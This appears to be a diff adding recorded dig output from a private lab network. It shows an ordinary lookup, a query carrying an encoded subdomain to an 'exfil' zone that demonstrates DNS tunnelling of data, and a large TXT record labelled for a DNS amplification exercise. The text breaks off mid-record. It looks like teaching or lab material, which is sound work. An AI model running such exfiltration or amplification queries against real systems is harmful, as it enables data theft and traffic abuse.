@@ -1,0 +1,8 @@
+$ dig @172.28.50.53 www.lab.local A +noall +answer
+www.lab.local.		300	IN	A	172.28.50.20
+
+$ dig @172.28.50.53 uvg4ugbfgc5r23itftpnmi33f3mr4p.3sd7frs4ixisknmsj4tvodiyf6geqa.exfil.lab.local TXT +noall +answer
+uvg4ugbfgc5r23itftpnmi33f3mr4p.3sd7frs4ixisknmsj4tvodiyf6geqa.exfil.lab.local. 60 IN TXT "ACK-CU2"
+
+$ dig @172.28.50.53 big.lab.local TXT +noall +answer
+big.lab.local.		60	IN	TXT	"AMPLIFICACION-DNS-AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
